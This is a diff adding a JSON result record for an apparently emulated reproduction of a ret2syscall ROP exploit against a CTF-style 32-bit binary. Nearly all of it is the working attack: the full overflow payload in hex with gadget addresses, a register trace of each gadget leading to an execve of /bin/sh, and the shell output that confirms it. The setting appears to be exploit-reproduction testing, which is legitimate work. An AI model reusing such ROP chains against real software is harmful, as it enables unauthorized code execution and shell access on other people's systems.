@@ -1,0 +1,98 @@
+{
+  "case": "ret2syscall",
+  "result": "PASS",
+  "target": "ret2syscall/rop",
+  "target_sha256_before": "d0886c2165237b999c74266dae44eeb1e206c7f4deeb25687b20e95b830d86fe",
+  "target_sha256_after": "d0886c2165237b999c74266dae44eeb1e206c7f4deeb25687b20e95b830d86fe",
+  "target_unchanged": true,
+  "payload_len": 144,
+  "payload_sha256": "93fa9b35dc9c6c04e3817f1ee18c8c4706aefb7a54cdde6b774bbba5b6f8ddae",
+  "payload_hex": "4141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414196b10b080b00000091eb06080000000008e40b086aeb06080000000021940408",
+  "stdin_chunks_hex": [
+    "4141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414141414196b10b080b00000091eb06080000000008e40b086aeb060800000000219404080a",
+    "6563686f20524f505f524550524f5f4f4b5f7265743273797363616c6c0a",
+    "7077640a",
+    "6563686f20242828362a3729290a",
+    "657869740a"
+  ],
+  "emulator": "Qiling 1.4.6 / Unicorn 2.1.4, x86_32 user mode; guest libc 2.27 (Ubuntu GLIBC 2.27-3ubuntu1)",
+  "run_status": null,
+  "error": null,
+  "elapsed_seconds": 0.133,
+  "emulator_shims": [
+    "execve(path, NULL, NULL) normalized to a one-element argv for Qiling's loader"
+  ],
+  "checks": {
+    "marker_echoed": true,
+    "arithmetic_42_returned": true,
+    "pwd_root_returned": true,
+    "status": null,
+    "error": null
+  },
+  "traced_events": [
+    {
+      "event": "gadget entered",
+      "address": "0x80bb196",
+      "instruction": "pop eax; ret",
+      "registers": {
+        "eip": 134984086,
+        "esp": 2146684416,
+        "ebp": 1094795585,
+        "eax": 0,
+        "ebx": 134513064,
+        "ecx": 4222427784,
+        "edx": 135181536
+      }
+    },
+    {
+      "event": "gadget entered",
+      "address": "0x806eb91",
+      "instruction": "pop ecx; pop ebx; ret",
+      "registers": {
+        "eip": 134671249,
+        "esp": 2146684424,
+        "ebp": 1094795585,
+        "eax": 11,
+        "ebx": 134513064,
+        "ecx": 4222427784,
+        "edx": 135181536
+      }
+    },
+    {
+      "event": "gadget entered",
+      "address": "0x806eb6a",
+      "instruction": "pop edx; ret",
+      "registers": {
+        "eip": 134671210,
+        "esp": 2146684436,
+        "ebp": 1094795585,
+        "eax": 11,
+        "ebx": 134997000,
+        "ecx": 0,
+        "edx": 135181536
+      }
+    },
+    {
+      "event": "gadget entered",
+      "address": "0x8049421",
+      "instruction": "int 0x80",
+      "registers": {
+        "eip": 134517793,
+        "esp": 2146684444,
+        "ebp": 1094795585,
+        "eax": 11,
+        "ebx": 134997000,
+        "ecx": 0,
+        "edx": 0
+      }
+    },
+    {
+      "event": "execve syscall entered",
+      "pathname": "/bin/sh",
+      "guest_ecx_argv": "NULL",
+      "guest_edx_envp": "NULL",
+      "shim": "argv vector [0x80be408, 0] placed at 0x7ff3cd9c"
+    }
+  ],
+  "raw_output_latin1": "This time, no system() and NO SHELLCODE!!!\nWhat do you plan to do?\n/bin/sh: 0: can't access tty; job control turned off\n$ ROP_REPRO_OK_ret2syscall\n$ /\n$ 42\n$ "
+}
